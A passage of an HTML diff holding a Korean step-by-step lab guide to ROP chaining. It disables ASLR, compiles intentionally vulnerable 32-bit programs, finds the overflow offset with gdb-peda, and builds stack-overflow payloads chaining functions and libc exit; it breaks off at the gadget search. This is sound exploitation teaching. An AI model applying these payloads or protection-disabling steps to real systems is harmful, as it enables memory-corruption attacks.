+    <button class="btn" id="srcall" style="margin-left:auto">소스 모두 펼치기</button>
+  </header>
+</section>
+
+<div id="stages"></div>
+
+<section class="panel">
+  <header><span class="tag">부록</span><h2>파일 · 명령 한눈에</h2></header>
+  <div class="body">
+    <h3>파일</h3>
+    <table class="keys">
+      <tr><th>파일</th><th>내용</th><th>공정</th></tr>
+      <tr><td class="mono">lab_start.bat</td><td>실습 창을 연다. 이미지가 없으면 먼저 만든다. 닫을 때 ASLR 을 2로 되돌린다</td><td>0, 9</td></tr>
+      <tr><td class="mono">env\Dockerfile</td><td>실습 환경 정의: Debian 11.0 (gcc 10.2.1, glibc 2.31-13, gdb 10.1 + peda, Python 2.7.18)</td><td>0</td></tr>
+      <tr><td class="mono">main\rop1a.c</td><td>1차 체인의 취약 프로그램. 인자 없는 함수 rop1 · rop2 · rop3</td><td>1 ~ 4</td></tr>
+      <tr><td class="mono">main\rop1b.c</td><td>2차 체인의 취약 프로그램. rop2(int a), rop3(int a, int b)</td><td>5 ~ 8</td></tr>
+      <tr><td class="mono">main\payload.py</td><td>2차 체인을 struct.pack 으로 만들어 실행하는 스크립트 (Python 2)</td><td>8</td></tr>
+    </table>
+    <h3 class="sub">명령</h3>
+    <table class="keys">
+      <tr><th>명령</th><th>하는 일</th><th>공정</th></tr>
+      <tr><td class="mono">echo 0 &gt; /proc/sys/kernel/randomize_va_space</td><td>ASLR 끄기 (2 를 쓰면 다시 켠다)</td><td>0, 9</td></tr>
+      <tr><td class="mono">gcc -m32 -fno-stack-protector -z execstack rop1a.c -o rop1a</td><td>취약 프로그램 컴파일 (rop1b 도 같은 옵션)</td><td>1, 5</td></tr>
+      <tr><td class="mono">gdb rop1a → b main → r → p rop1 …</td><td>함수와 exit 의 주소 읽기</td><td>1, 5</td></tr>
+      <tr><td class="mono">pattern create 200 → r '패턴' → pattern offset AA8A</td><td>복귀 주소까지의 거리(112) 구하기</td><td>2</td></tr>
+      <tr><td class="mono">./rop1a "$(python -c 'print "A"*108 + "BBBB" + …')"</td><td>1차 체인 실행</td><td>3</td></tr>
+      <tr><td class="mono">b *vulnerable+42 → r "$(…)" → x/32x $esp-112 → c</td><td>ret 마다 스택 맨 위가 소비되는 것 보기</td><td>4</td></tr>
+      <tr><td class="mono">ropgadget → x/2i 주소</td><td>가젯 주소 찾기와 확인</td><td>5</td></tr>
+      <tr><td class="mono">./rop1b "$(python -c 'print … ')"</td><td>2차 체인 실행</td><td>6</td></tr>
+      <tr><td class="mono">b *rop3+48 → r "$(…)" → si × 4 → c</td><td>pop pop ret 가젯을 한 줄씩 보기</td><td>7</td></tr>
+      <tr><td class="mono">python payload.py</td><td>struct.pack 으로 만든 2차 체인 실행</td><td>8</td></tr>
+    </table>
+    <h3 class="sub">참고 자료</h3>
+    <ul class="refs">
+      <li><a href="https://www.ired.team/offensive-security/code-injection-process-injection/binary-exploitation/rop-chaining-return-oriented-programming" target="_blank" rel="noopener">ired.team — ROP Chaining: Return Oriented Programming</a> · 예제 프로그램과 실습 구성의 바탕이 된 글</li>
+      <li><a href="https://github.com/longld/peda" target="_blank" rel="noopener">PEDA</a> · 이 실습에서 쓰는 gdb 확장</li>
+    </ul>
+  </div>
+</section>
+
+</div>
+<aside class="side" id="record">
+  <div class="sidehd"><span class="tag">기록표</span><b>내가 찾은 주소</b></div>
+  <div class="rec" id="rec"></div>
+  <div class="small sidenote">적으면 명령어와 도면에 자동으로 들어간다. <code>0x</code> 는 붙여도 되고 빼도 된다. 흐린 예시는 검증 환경에서 나온 값이다. 화면에서 직접 읽어서 적는다.</div>
+</aside>
+</div>
+</div>
+
+<script>
+// ---------- 기록표 항목 ----------
+// ex = 검증 환경의 실습 이미지에서 나온 값. 예시로 보여 준다.
+const FIELDS = [
+  {k:"a1", n:"① rop1",    g:"rop1a · 공정 1", from:"공정 1-4 · p rop1",    ex:"565561a9", pre:"5655"},
+  {k:"a2", n:"② rop2",    g:"rop1a · 공정 1", from:"공정 1-4 · p rop2",    ex:"565561d4", pre:"5655"},
+  {k:"a3", n:"③ rop3",    g:"rop1a · 공정 1", from:"공정 1-4 · p rop3",    ex:"565561ff", pre:"5655"},
+  {k:"x",  n:"④ exit",    g:"rop1a · 공정 1", from:"공정 1-4 · p exit",    ex:"f7e11950", pre:"f7"},
+  {k:"b1", n:"⑤ rop1",    g:"rop1b · 공정 5", from:"공정 5-6 · p rop1",    ex:"565561b9", pre:"5655"},
+  {k:"b2", n:"⑥ rop2",    g:"rop1b · 공정 5", from:"공정 5-6 · p rop2",    ex:"565561e4", pre:"5655"},
+  {k:"b3", n:"⑦ rop3",    g:"rop1b · 공정 5", from:"공정 5-6 · p rop3",    ex:"56556212", pre:"5655"},
+  {k:"g1", n:"⑧ popret",  g:"rop1b · 공정 5", from:"공정 5-4 · ropgadget", ex:"5655601e", pre:"5655"},
+  {k:"g2", n:"⑨ pop2ret", g:"rop1b · 공정 5", from:"공정 5-4 · ropgadget", ex:"5655630a", pre:"5655"},
+];
+const F = {}; FIELDS.forEach(f => F[f.k] = f);
+
+const PATTERN = String.raw`'AAA%AAsAABAA$AAnAACAA-AA(AADAA;AA)AAEAAaAA0AAFAAbAA1AAGAAcAA2AAHAAdAA3AAIAAeAA4AAJAAfAA5AAKAAgAA6AALAAhAA7AAMAAiAA8AANAAjAA9AAOAAkAAPAAlAAQAAmAARAAoAASAApAATAAqAAUAArAAVAAtAAWAAuAAXAAvAAYAAwAAZAAxAAyA'`;
+// {{a1}} 은 기록표 값의 리틀엔디언 표기(\xa9\x61\x55\x56)로, {{a1:x}} 는 16진수 그대로(565561a9)로 바뀐다.
+const ONE1 = String.raw`"$(python -c 'print "A"*108 + "BBBB" + "{{a1}}" + "{{a2}}" + "{{a3}}" +  "{{x}}"')"`;
+const ONE2 = String.raw`"$(python -c 'print "A"*108 + "BBBB" + "{{b1}}" + "{{b2}}" + "{{g1}}" + "\xef\xbe\xef\xbe" + "{{b3}}" + "{{g2}}" + "\xad\xde\xad\xde" + "\xd3\xc0\xd3\xc0" + "{{x}}" ')"`;
+
+// ---------- 공정 데이터 ----------
+// c 의 각 줄은 명령 하나다. 앞에 sh: / gdb: / py: 를 붙이면 그 줄만 다른 창의 명령으로 표시한다.
+const STAGES = [
+{ id:"s0", no:"0", name:"준비", mn:"준비",
+  goal:"실습 환경(리눅스 컨테이너)을 띄우고 ASLR 을 끈다.", steps:[
+  { w:"you", t:"실습 창 열기",
+    say:"이 실습은 32비트 gcc, gdb-peda, Python 2 를 쓴다. <code>lab_start.bat</code> 은 이 도구들이 들어 있는 리눅스(Debian 11.0)를 Docker 컨테이너로 띄우고, <code>main</code> 폴더를 그 안의 <code>/root/labs/rop1</code> 로 연결한다.",
+    d:"Docker Desktop 을 켜 둔 상태에서, 탐색기로 <code>ROPChaining</code> 폴더를 열고 <code>lab_start.bat</code> 을 더블클릭한다. 이 창을 실습 내내 켜 둔다. 이 문서의 <b>복사</b> 버튼으로 복사한 명령은 창에서 마우스 오른쪽 클릭(또는 <kbd>Ctrl</kbd>+<kbd>V</kbd>)으로 붙여 넣고 <kbd>Enter</kbd> 를 친다.",
+    src:["bat","docker"],
+    see:"처음 실행하면 <code>Building the lab image</code> 가 나오고 실습 이미지를 만든다(5분쯤 걸리고, 처음 한 번뿐이다). 끝나면 맨 아랫줄이 아래 프롬프트가 된다.", out:"root@rop-lab:~/labs/rop1#",
+    q:"root@rop-lab 프롬프트가 떴나?", no:[
+      "<code>Docker Desktop is not running</code> → Docker Desktop 을 실행하고 준비될 때까지 기다린 뒤 다시 더블클릭한다.",
+      "<code>Build failed</code> → 이미지를 만들 때 패키지를 내려받는다. 인터넷 연결을 확인하고 다시 더블클릭한다.",
+      "창을 하나 더 쓰고 싶으면 lab_start.bat 을 한 번 더 더블클릭한다. 같은 컨테이너에 두 번째 셸이 붙는다."],
+    why:"요즘 리눅스 배포판에는 Python 2 가 들어 있지 않아서 <code>python -c 'print \"A\"*108 …'</code> 같은 명령이 그대로는 돌지 않는다. 또 컴파일러와 libc 의 버전이 다르면 함수 주소가 이 설명서의 예시와 달라진다. 그래서 환경을 이미지로 고정했다. 어느 PC 에서 해도 같은 컴파일러와 같은 libc 가 쓰인다." },
+  { w:"cmd", t:"자료와 도구 확인",
+    say:["<code>main</code> 폴더의 실습 파일 세 개가 보이는지 확인한다.", "이 실습의 <code>python</code> 명령은 Python 2 문법이다. 2.7 인지 확인한다."],
+    c:["ls","python --version"],
+    see:"", out:"payload.py  rop1a.c  rop1b.c\nPython 2.7.18",
+    q:"파일 세 개와 Python 2.7.18 이 보이나?", no:["파일이 안 보인다 → lab_start.bat 만 다른 곳으로 옮겨 실행했다. <code>ROPChaining</code> 폴더째로 두고 그 안에서 실행한다."] },
+  { w:"cmd", t:"ASLR 끄기",
+    say:["지금 값을 본다. <code>2</code> 는 ASLR 이 켜져 있다는 뜻이다.", "ASLR 을 끈다. 프로그램과 라이브러리가 실행할 때마다 같은 주소에 놓이게 된다.", "바뀌었는지 다시 본다."],
+    c:["cat /proc/sys/kernel/randomize_va_space","echo 0 > /proc/sys/kernel/randomize_va_space","cat /proc/sys/kernel/randomize_va_space"],
+    see:"첫 명령은 <code>2</code>, 둘째 명령은 아무것도 찍지 않고, 셋째 명령이 <code>0</code> 을 찍는다.", out:"2\n0",
+    q:"마지막에 0 이 찍혔나?", no:["<code>Read-only file system</code> → lab_start.bat 이 아닌 방법으로 컨테이너를 띄웠다. 창을 닫고 0-1 부터 한다."],
+    why:"ASLR 이 켜져 있으면 프로그램과 libc(<code>exit</code> 가 들어 있는 곳)가 실행마다 다른 주소에 올라간다. gdb 에서 읽은 주소를 페이로드에 적어도 다음 실행에서는 틀린 주소가 된다. 이 설정은 컨테이너 안에서 바꿔도 <b>WSL2 전체</b>(다른 WSL 배포판, 다른 컨테이너)에 적용된다. 그래서 공정 9에서 2로 되돌린다." },
+]},
+
+{ id:"s1", no:"1", name:"[1차] 컴파일 · 주소 찾기", mn:"[1차] 주소",
+  goal:"rop1a 를 만들고, 페이로드에 넣을 주소 4개(rop1, rop2, rop3, exit)를 gdb 로 읽는다.", steps:[
+  { w:"cmd", t:"취약한 코드 읽기",
+    say:"<code>main</code> → <code>vulnerable</code> → <code>strcpy</code> 순서로 실행되는 작은 프로그램이다. <code>rop1</code> · <code>rop2</code> · <code>rop3</code> 은 어디에서도 부르지 않는다.",
+    c:["cat rop1a.c"], src:["rop1a"],
+    see:"주석과 소스가 출력된다. <code>rop1()</code>, <code>rop2()</code>, <code>rop3()</code>, <code>vulnerable()</code>, <code>main()</code> 다섯 함수.",
+    why:"<b>목표:</b> <code>vulnerable()</code> 의 스택 오버플로를 이용해, 정상 실행에서는 불리지 않는 <code>rop1()</code> → <code>rop2()</code> → <code>rop3()</code> 을 차례로 실행시키고, 마지막에 libc 의 <code>exit()</code> 를 불러 크래시 없이 끝낸다. 함수 호출이 사슬처럼 이어져서 ROP <b>체인</b>이라고 부른다. 그러려면 스택이 도면 B-1 처럼 채워져야 한다." },
+  { w:"cmd", t:"컴파일",
+    say:["32비트로, 스택 보호(카나리) 없이 컴파일한다.", "실행 파일이 생겼는지 본다."],
+    c:["gcc -m32 -fno-stack-protector -z execstack rop1a.c -o rop1a","ls"], src:["gcc"],
+    see:"gcc 는 아무것도 찍지 않는다(경고도 오류도 없다). <code>ls</code> 에 <code>rop1a</code> 가 추가된다.", out:"payload.py  rop1a  rop1a.c  rop1b.c",
+    q:"rop1a 가 생겼나?", no:["오류가 나오면 명령을 복사 버튼으로 다시 붙여 넣는다. 소스는 고치지 않는다."] },
+  { w:"dbg", t:"gdb 로 열고 main 까지 실행",
+    say:["gdb-peda 로 rop1a 를 연다. 안내문 여러 줄 뒤에 <code>gdb-peda$</code> 프롬프트가 나온다. 아직 프로그램은 실행 전이다.", "main 에 중단점을 건다.", "프로그램을 실행한다. main 에 들어서자마자 멈춘다. 프로그램과 libc 가 메모리에 올라와야 실제 주소가 정해지므로, 주소를 읽기 전에 먼저 실행해 두는 것이다."],
+    c:["sh:gdb rop1a","b main","r"],
+    see:"<code>b main</code> 뒤에 <code>Breakpoint 1 at 0x1263</code>. <code>r</code> 뒤에 registers / code / stack 세 칸(도면 B-6)이 그려지고 마지막 줄이 아래와 같다.", out:"Breakpoint 1, 0x56556263 in main ()",
+    q:"main 에서 멈췄나?", no:[
+      "<code>The program is not being run.</code> → <code>c</code> 를 쳤다. <code>c</code> 는 멈춰 있는 프로그램을 이어서 실행하는 명령이다. 아직 시작 전이므로 <code>r</code> 로 시작한다.",
+      "프롬프트가 <code>(gdb)</code> 다 → peda 가 붙지 않았다. <code>q</code> 로 나가서 lab_start.bat 으로 연 창인지 확인한다."],
+    why:"<code>0x1263</code> 은 파일 안에서의 위치이고, 실행하면 <code>0x56555000</code> 이 더해져 <code>0x56556263</code> 이 된다. 어느 주소에 올려도 동작하게 만든 실행 파일(PIE)이라서 그렇다. ASLR 을 껐기 때문에 더해지는 값이 매번 같다." },
+  { w:"dbg", t:"함수 주소 4개 읽기",
+    say:"이름으로 주소를 출력한다. <code>rop1</code> ~ <code>rop3</code> 은 rop1a 안에 있고, <code>exit</code> 는 프로그램이 불러온 libc 안에 있다.",
+    d:"아래 네 명령을 차례로 치고, 각 줄 끝의 주소를 오른쪽 <b>기록표</b> ①②③④ 에 적는다.",
+    c:["p rop1","p rop2","p rop3","p exit"],
+    see:"①②③ 은 <code>5655</code> 로, ④ 는 <code>f7</code> 로 시작한다. 검증 환경에서 나온 값:",
+    out:"$1 = {<text variable, no debug info>} 0x565561a9 <rop1>\n$2 = {<text variable, no debug info>} 0x565561d4 <rop2>\n$3 = {<text variable, no debug info>} 0x565561ff <rop3>\n$4 = {<text variable, no debug info>} 0xf7e11950 <exit>",
+    q:"①②③④ 를 적었나?", no:[
+      "<code>0x11a9</code> 처럼 짧은 값이 나온다 → 실행 전에 읽었다. 1-3 의 <code>r</code> 을 먼저 한다.",
+      "<code>p exit</code> 에 <code>No symbol table is loaded.</code> → 같은 이유다. libc 는 실행해야 올라온다."],
+    why:"①②③ 은 같은 실습 이미지에서 같은 소스를 컴파일한 것이라 어느 PC 에서나 같은 값이다. ④ <code>exit</code> 는 libc 가 올라가는 위치가 커널에 따라 달라서 PC 마다 다를 수 있다. 달라도 끝 세 자리는 <code>950</code> 이다. libc 안에서 exit 의 위치가 <code>0x37950</code> 이고, libc 는 <code>0x1000</code> 단위의 주소에 올라가기 때문이다." },
+  { w:"dbg", t:"gdb 나가기",
+    say:"주소를 다 읽었으니 gdb 를 닫는다. 프로그램이 main 에서 멈춘 채 살아 있어서, 정말 끝낼지 묻는다.",
+    c:["q"],
+    see:"<code>Quit anyway? (y or n)</code> 에 <code>y</code> <kbd>Enter</kbd>. 프롬프트가 <code>root@rop-lab:~/labs/rop1#</code> 로 돌아온다." },
+]},
+
+{ id:"s2", no:"2", name:"[1차] EIP 오프셋", mn:"[1차] 오프셋",
+  goal:"A 를 몇 개 넣어야 vulnerable() 의 복귀 주소에 닿는지 구한다. 답은 112.", steps:[
+  { w:"dbg", t:"패턴 만들기",
+    say:["다시 gdb 로 연다. 이번에는 중단점을 걸지 않는다.", "peda 가 200글자짜리 패턴을 만든다. 어느 4글자를 잘라도 패턴 안에서 한 곳에만 나오는 문자열이다."],
+    c:["sh:gdb rop1a","pattern create 200"],
+    see:"작은따옴표로 감싼 200글자가 한 줄로 나온다.", out:PATTERN },
+  { w:"dbg", t:"패턴을 인자로 넣어 실행",
+    say:"방금 나온 패턴을 프로그램의 첫 번째 인자로 주고 실행한다. 100바이트 칸에 200글자가 복사되어 복귀 주소까지 덮이고, <code>vulnerable()</code> 이 돌아갈 때 패턴의 일부가 EIP 로 들어가 프로그램이 죽는다.",
+    c:["r "+PATTERN],
+    see:"<code>Program received signal SIGSEGV, Segmentation fault.</code> 로 멈춘다. registers 칸의 <b>EIP</b> 줄과 맨 아래 두 줄:",
+    out:"EBP: 0x6941414d ('MAAi')\nEIP: 0x41384141 ('AA8A')\n   …\nStopped reason: SIGSEGV\n0x41384141 in ?? ()",
+    q:"EIP 가 0x41384141 ('AA8A') 인가?", no:[
+      "<code>exited normally</code> 로 그냥 끝났다 → 패턴 없이 <code>r</code> 만 쳤다. 복사 버튼으로 다시 한다.",
+      "<code>Start it from the beginning? (y or n)</code> 를 묻는다 → 앞의 gdb 를 닫지 않았다. <code>y</code> 를 치고, main 중단점에서 멈추면 <code>c</code> 를 한 번 친다."],
+    why:"EIP 에 들어간 것은 주소가 아니라 패턴의 글자 4개(<code>41 41 38 41</code> = A, A, 8, A)다. 복귀 주소 자리에 있던 4바이트를 CPU 가 그대로 주소로 믿고 점프하려 했다는 뜻이다." },
+  { w:"dbg", t:"오프셋 계산",
+    say:"EIP 에 들어간 4글자가 패턴의 몇 번째에서 시작하는지 찾는다. 그 숫자가 버퍼 시작부터 복귀 주소까지의 거리다.",
+    c:["pattern offset AA8A"],
+    see:"", out:"AA8A found at offset: 112",
+    q:"112 가 나왔나?", no:["앞 상자에서 EIP 의 글자가 AA8A 가 아니었다면 그 글자를 넣는다. 소스를 고치지 않고 이 환경에서 컴파일했다면 112 다."],
+    why:"112 = <code>A</code> 108개 + <code>BBBB</code> 4개. <code>vulnerable()</code> 은 버퍼를 <code>ebp-0x6c</code>(= EBP 에서 108바이트 아래)에 잡는다. 버퍼에서 108바이트 올라가면 저장된 EBP 4바이트, 그 위가 복귀 주소다(도면 B-1). 페이로드에서 <code>BBBB</code> 를 따로 적는 것은 그 4바이트가 EBP 자리임을 드러내기 위해서다. <code>disas vulnerable</code> 을 치면 <code>lea edx,[ebp-0x6c]</code> 줄에서 108 을 직접 볼 수 있다." },
+  { w:"dbg", t:"gdb 나가기",
+    say:"죽은 프로그램이 gdb 에 붙잡힌 채 남아 있어서 이번에도 묻는다.",
+    c:["q"],
+    see:"<code>Quit anyway? (y or n)</code> 에 <code>y</code> <kbd>Enter</kbd>." },
+]},
+
+{ id:"s3", no:"3", name:"[1차] 익스플로잇", mn:"[1차] 익스플로잇",
+  goal:"주소 4개와 오프셋으로 페이로드를 만들어 rop1a 에 넣는다.", steps:[
+  { w:"cmd", t:"페이로드를 넣어 실행",
+    say:"Python 2 가 <code>A</code> 108개 + <code>BBBB</code> + 주소 4개를 바이트로 출력하고, 셸이 그 출력을 통째로 <code>rop1a</code> 의 첫 번째 인자로 넘긴다. 주소는 낮은 바이트부터 적는다(리틀엔디언). 도면 B-3 의 상자를 왼쪽부터 이어 붙인 것이다.",
+    c:["./rop1a "+ONE1], src:["one1"],
+    see:"세 줄이 차례로 찍히고, 오류 메시지 없이 프롬프트가 돌아온다.", out:"ROP 1!\nROP 2!\nROP 3!",
+    q:"세 줄만 찍히고 조용히 끝났나?", no:[
+      "세 줄 뒤에 <code>Segmentation fault</code> 나 <code>Aborted</code> 가 붙는다 → 마지막 주소(④ exit)가 틀렸다. 설명서의 예시 값이 아니라 1-4 에서 내 화면에 나온 값을 기록표에 적는다.",
+      "아무것도 안 찍히고 <code>Segmentation fault</code> → ASLR 이 켜져 있다(0-3). 아니면 ① 이 틀렸다.",
+      "<code>&gt;</code> 만 나오고 멈춰 있다 → 따옴표가 덜 붙었다. <kbd>Ctrl</kbd>+<kbd>C</kbd> 를 누르고 복사 버튼으로 다시 한다."],
+    why:"<code>ROP 3!</code> 뒤에 크래시가 없는 것은 <code>rop3()</code> 이 돌아갈 곳으로 <code>exit()</code> 를 적어 두었기 때문이다. 바로 이어서 <code>echo $?</code> 를 치면 종료 코드 <code>48</code> 이 나온다. <code>exit()</code> 가 인자로 읽는 자리에 스택에 남아 있던 값이 있어서 0 이 아닌 것이다." },
+]},
+
+{ id:"s4", no:"4", name:"[1차] 스택 확인", mn:"[1차] 스택 확인",
+  goal:"같은 페이로드를 gdb 안에서 실행해, ret 이 실행될 때마다 스택 맨 위의 주소가 하나씩 소비되는 것을 본다.", steps:[
+  { w:"dbg", t:"ret 네 곳에 중단점 걸기",
+    say:["gdb 로 연다.", "<code>vulnerable()</code> 의 마지막 명령 <code>ret</code> 에 중단점을 건다. <code>*vulnerable+42</code> 는 “vulnerable 시작에서 42바이트 뒤의 명령”이라는 뜻이다.", null, null, "<code>rop1()</code>, <code>rop2()</code>, <code>rop3()</code> 의 <code>ret</code> 에도 건다. 세 함수 모두 시작에서 42바이트 뒤가 <code>ret</code> 이다."],
+    c:["sh:gdb rop1a","b *vulnerable+42","b *rop1+42","b *rop2+42","b *rop3+42"],
+    see:"중단점마다 한 줄씩 나온다. 실행 전이라 주소가 파일 안의 위치로 보인다.", out:"Breakpoint 1 at 0x1254\nBreakpoint 2 at 0x11d3\nBreakpoint 3 at 0x11fe\nBreakpoint 4 at 0x1229",
+    q:"중단점 4개가 걸렸나?", no:["<code>No symbol \"vulnerable\" in current context.</code> → 철자를 확인한다. 복사 버튼을 쓴다."],
+    why:"+42 는 어디서 나왔나: <code>disas vulnerable</code> 을 치면 함수의 명령이 전부 나오고, 마지막 줄이 <code>&lt;+42&gt;: ret</code> 이다. <code>disas rop1</code> 도 마찬가지로 <code>&lt;+42&gt;: ret</code> 으로 끝난다." },
+  { w:"dbg", t:"페이로드를 넣어 실행 → vulnerable 의 ret",
+    say:"3-1 과 같은 페이로드를 gdb 안에서 넣는다. <code>strcpy</code> 가 스택을 다 덮은 뒤, <code>vulnerable()</code> 이 돌아가기 직전(<code>ret</code> 실행 전)에 멈춘다.",
+    c:["r "+ONE1],
+    see:"마지막 줄이 <code>Breakpoint 1, 0x56556254 in vulnerable ()</code>. code 칸의 <code>=&gt;</code> 가 <code>ret</code> 을 가리키고, stack 칸 위 네 줄이 내가 넣은 주소 네 개다.",
+    out:"EBP: 0x42424242 ('BBBB')\nESP: 0xffffdc6c --> 0x565561a9 (<rop1>:  push   ebp)\nEIP: 0x56556254 (<vulnerable+42>:  ret)\n   …\n=> 0x56556254 <vulnerable+42>:  ret\n   …\n0000| 0xffffdc6c --> 0x565561a9 (<rop1>:  push   ebp)\n0004| 0xffffdc70 --> 0x565561d4 (<rop2>:  push   ebp)\n0008| 0xffffdc74 --> 0x565561ff (<rop3>:  push   ebp)\n0012| 0xffffdc78 --> 0xf7e11950 (<exit>:  call   0xf7f1c369)",
+    q:"stack 칸 위 네 줄이 rop1, rop2, rop3, exit 인가?", no:[
+      "<code>&lt;rop1&gt;</code> 같은 이름이 안 붙거나 순서가 다르다 → 기록표 값이 틀렸다. 1-4 로 간다.",
+      "왼쪽의 스택 주소(<code>0xffffdc6c</code>)와 <code>exit</code> 주소는 PC 에 따라 달라도 된다."],
+    why:"<code>ret</code> 은 스택 맨 위(<code>0000|</code> 줄)의 4바이트를 꺼내 EIP 에 넣는다. 원래 그 자리에는 main 으로 돌아가는 주소가 있었는데 지금은 <code>rop1</code> 의 주소다. EBP 가 <code>BBBB</code> 인 것은 바로 앞의 <code>leave</code> 가 +108 자리의 4바이트를 EBP 로 꺼냈기 때문이다." },
+  { w:"dbg", t:"덮어쓴 스택 전체 보기",
+    say:"지금의 ESP 에서 112바이트 아래, 즉 버퍼 시작부터 4바이트씩 32개를 16진수로 본다.",
+    c:["x/32x $esp-112"],
+    see:"<code>0x41414141</code> 이 27칸(A 108개), <code>0x42424242</code> 가 한 칸(BBBB), 마지막 줄에 주소 네 개.",
+    out:"0xffffdbfc:  0x41414141  0x41414141  0x41414141  0x41414141\n0xffffdc0c:  0x41414141  0x41414141  0x41414141  0x41414141\n0xffffdc1c:  0x41414141  0x41414141  0x41414141  0x41414141\n0xffffdc2c:  0x41414141  0x41414141  0x41414141  0x41414141\n0xffffdc3c:  0x41414141  0x41414141  0x41414141  0x41414141\n0xffffdc4c:  0x41414141  0x41414141  0x41414141  0x41414141\n0xffffdc5c:  0x41414141  0x41414141  0x41414141  0x42424242\n0xffffdc6c:  0x565561a9  0x565561d4  0x565561ff  0xf7e11950",
+    q:"A · BBBB · 주소 4개 순서인가?", no:["마지막 줄이 주소가 아니다 → 4-2 를 지나지 않았다. <code>Breakpoint 1</code> 에서 멈춘 상태에서 친다."],
+    why:"페이로드의 n번째 바이트가 버퍼 시작 + n 에 그대로 놓였다. 도면 B-3 의 상자 순서와 같다." },
+  { w:"dbg", t:"계속 → rop1 의 ret",
+    say:"계속 실행한다. <code>ret</code> 이 <code>rop1</code> 주소를 꺼내 그리로 점프하고, <code>rop1()</code> 이 <code>ROP 1!</code> 을 찍은 뒤 자기의 <code>ret</code> 직전에서 멈춘다.",
+    c:["c"],
+    see:"<code>ROP 1!</code> 이 찍히고 화면이 다시 그려진다. 마지막 줄 <code>Breakpoint 2, 0x565561d3 in rop1 ()</code>. stack 칸 맨 윗줄이 <code>rop2</code> 로 바뀌었다.",
+    out:"=> 0x565561d3 <rop1+42>:  ret\n   …\n0000| 0xffffdc70 --> 0x565561d4 (<rop2>:  push   ebp)\n0004| 0xffffdc74 --> 0x565561ff (<rop3>:  push   ebp)\n0008| 0xffffdc78 --> 0xf7e11950 (<exit>:  call   0xf7f1c369)",
+    why:"앞의 <code>ret</code> 이 4바이트를 꺼내 갔으므로 ESP 가 4 늘었다(<code>…6c</code> → <code>…70</code>). <code>rop1()</code> 은 평범한 함수라서 끝에서 또 <code>ret</code> 을 하고, 그 <code>ret</code> 은 지금 맨 위에 있는 <code>rop2</code> 주소를 꺼낸다." },
+  { w:"dbg", t:"계속 → rop2 의 ret",
+    say:"<code>rop2()</code> 가 <code>ROP 2!</code> 를 찍고 자기의 <code>ret</code> 직전에서 멈춘다.",
+    c:["c"],
+    see:"마지막 줄 <code>Breakpoint 3, 0x565561fe in rop2 ()</code>. 맨 윗줄이 <code>rop3</code>.",
+    out:"=> 0x565561fe <rop2+42>:  ret\n   …\n0000| 0xffffdc74 --> 0x565561ff (<rop3>:  push   ebp)\n0004| 0xffffdc78 --> 0xf7e11950 (<exit>:  call   0xf7f1c369)" },
+  { w:"dbg", t:"계속 → rop3 의 ret",
+    say:"<code>rop3()</code> 이 <code>ROP 3!</code> 을 찍고 자기의 <code>ret</code> 직전에서 멈춘다.",
+    c:["c"],
+    see:"마지막 줄 <code>Breakpoint 4, 0x56556229 in rop3 ()</code>. 맨 윗줄이 <code>exit</code>.",
+    out:"=> 0x56556229 <rop3+42>:  ret\n   …\n0000| 0xffffdc78 --> 0xf7e11950 (<exit>:  call   0xf7f1c369)",
+    q:"멈출 때마다 맨 윗줄이 rop2 → rop3 → exit 로 바뀌었나?", no:["중간에 <code>SIGSEGV</code> 로 멈췄다 → 그 직전에 맨 위에 있던 주소가 틀렸다. 기록표를 고치고 <code>q</code> → 4-1 부터 다시 한다."],
+    why:"스택에 적어 둔 주소 네 개가 <code>ret</code> 네 번에 하나씩 쓰였다. 도면 B-1 의 ① ~ ④ 다." },
+  { w:"dbg", t:"끝까지 실행하고 나가기",
+    say:["마지막 <code>ret</code> 이 <code>exit</code> 주소를 꺼내 점프하고, 프로그램이 스스로 종료한다.", "프로그램이 이미 끝났으므로 묻지 않고 바로 나간다."],
+    c:["c","q"],
+    see:"<code>c</code> 뒤에 아래 줄이 나온다. process 번호는 다르다. <code>060</code> 은 8진수이고 10진수로 48 이다(3-1 의 종료 코드).", out:"[Inferior 1 (process 60) exited with code 060]" },
+]},
+
+{ id:"s5", no:"5", name:"[2차] 컴파일 · 가젯 · 주소", mn:"[2차] 가젯·주소",
+  goal:"인자를 받는 rop2(int a), rop3(int a, int b) 로 바뀐 rop1b 를 만들고, 가젯 2개와 함수 주소를 읽는다.", steps:[
+  { w:"cmd", t:"바뀐 코드 읽기",
+    say:"rop1a 와 다른 점은 <code>rop2</code> 가 인자 1개, <code>rop3</code> 이 인자 2개를 받아 16진수로 찍는다는 것뿐이다.",
+    c:["cat rop1b.c"], src:["rop1b"],
+    see:"주석과 소스가 출력된다. <code>rop2(int a)</code>, <code>rop3(int a, int b)</code>.",
+    why:"<b>목표:</b> 1차와 같은 순서로 부르되, 이번에는 <code>rop2</code> 에 인자 1개, <code>rop3</code> 에 인자 2개를 <b>스택으로</b> 넘긴다. 인자는 함수가 끝나도 스택에 그대로 남아서, 다음 <code>ret</code> 이 꺼낼 자리를 막는다. 그래서 인자를 치워 줄 가젯이 필요하다(도면 B-2)." },
+  { w:"cmd", t:"컴파일",
+    say:["rop1a 와 같은 옵션으로 rop1b 를 만든다.", "실행 파일이 생겼는지 본다."],
+    c:["gcc -m32 -fno-stack-protector -z execstack rop1b.c -o rop1b","ls"],
+    see:"<code>rop1b</code> 가 추가된다.", out:"payload.py  rop1a  rop1a.c  rop1b  rop1b.c",
+    q:"rop1b 가 생겼나?", no:["오류가 나오면 명령을 복사 버튼으로 다시 붙여 넣는다."],
+    why:"소스가 달라졌으므로 함수 주소도 rop1a 와 달라진다. 그래서 주소를 다시 읽는다." },
+  { w:"dbg", t:"gdb 로 열고 main 까지 실행",
+    say:["rop1b 를 gdb 로 연다.", "1-3 과 같다. main 에 중단점을 걸고", "실행해서 프로그램을 메모리에 올린다."],
+    c:["sh:gdb rop1b","b main","r"],
+    see:"", out:"Breakpoint 1, 0x5655627c in main ()",
+    q:"main 에서 멈췄나?", no:["1-3 의 조치와 같다."] },
+  { w:"dbg", t:"ROP 가젯 찾기",
+    say:"peda 가 실행 중인 rop1b 의 코드에서 자주 쓰는 가젯(<code>ret</code>, <code>pop; ret</code>, <code>pop; pop; ret</code> …)의 주소를 찾아 준다.",
+    d:"아래 명령을 치고 <code>popret</code> 을 기록표 ⑧, <code>pop2ret</code> 을 ⑨ 에 적는다.",
+    c:["ropgadget"],
+    see:"일곱 줄이 나온다. 같은 실습 이미지라면 어느 PC 에서나 같은 값이다.",
